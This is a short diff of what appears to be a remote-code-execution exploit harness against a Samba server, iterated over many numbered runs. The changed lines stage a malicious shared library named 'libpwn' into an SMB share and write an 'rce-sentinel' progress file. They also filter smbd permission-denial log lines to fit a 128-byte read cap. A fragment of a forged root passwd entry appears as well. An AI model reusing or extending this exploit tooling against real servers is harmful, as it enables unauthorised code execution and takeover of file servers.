@@ -956,10 +956,10 @@ printf 'P6K ' >> /scratch/rce-sentinel
 # byte sizes ride the SENTINEL instead (B=image payload, C=share copy; the
 # loader verdict itself rides the p6n console lines, run 102)
 cp /bin/libpwn.so /scratch/share/libpwn.sek
-printf 'L:%s L2:%s ' "$(stat -c %s /scratch/share/libpwn.so 2>/dev/null)" "$(stat -c %s /scratch/share/libpwn2.dat 2>/dev/null)" >> /scratch/rce-sentinel
-# the writeX narrative (run 116-121: ACCESS_DENIED on a write through a
-# force-user-root share) - the smbd level-5 decision lines ride the tail
-tail -c 100000 /scratch/smbd.log 2>/dev/null | grep -iE "write|denied|force|can_write|check_permission|share" | tail -3 | cut -c1-38 >> /scratch/rce-sentinel
+# run 123: the report must stay under the 128-byte read cap - ONE 38-char
+# smbd decision line only (runs 116-122: ACCESS_DENIED on a write through
+# a force-user-root share)
+tail -c 100000 /scratch/smbd.log 2>/dev/null | grep -iE "denied|force|can_write|check_permission|write" | tail -1 | cut -c1-38 >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
